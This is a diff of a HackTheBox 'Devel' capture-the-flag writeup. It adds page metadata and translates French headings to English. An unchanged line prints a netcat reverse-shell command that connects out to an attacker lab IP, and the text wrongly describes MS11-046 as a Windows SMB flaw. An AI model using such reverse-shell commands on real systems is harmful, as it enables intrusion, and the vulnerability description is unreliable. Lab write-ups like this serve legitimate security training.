@@ -1,9 +1,27 @@
 ---
+description: >-
+  Devel HackTheBox Easy Windows machine writeup covering SMB enumeration and privilege escalation, with practical commands, foothold analysis, and privilege escalation notes.
 icon: windows
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
-
-# Devel HackTheBox (compte-rendu)
-
+# Devel HackTheBox Writeup
 {% embed url="https://app.hackthebox.com/machines/Devel" %}
 
 ## Reconnaissance
@@ -150,7 +168,7 @@ C:\inetpub\wwwroot\nc.exe -e cmd 10.10.14.26 443
 
 <figure><img src="../../../.gitbook/assets/image (2518).png" alt=""><figcaption></figcaption></figure>
 
-## **Élévation de privilèges**
+## **Privilege Escalation**
 
 ### Kernel Explotation: <a href="#kernel-explotation" id="kernel-explotation"></a>
 
@@ -170,7 +188,7 @@ OS VERSION: 6.1.7600 N/A Build 7600
 
 <figure><img src="../../../.gitbook/assets/image (2523).png" alt=""><figcaption></figcaption></figure>
 
-### **Exploitation Vulnérabilité** MS11-046 <a href="#exploitation-vulnerabilite-ms16-032" id="exploitation-vulnerabilite-ms16-032"></a>
+### **Exploitation Vulnerability** MS11-046 <a href="#exploitation-vulnerabilite-ms16-032" id="exploitation-vulnerabilite-ms16-032"></a>
 
 Cela nous permet de savoir que la machine pourrait être vulnérable à certaines failles connues, telles que **MS11-046**, une vulnérabilité dans le service **Windows SMB**.
 
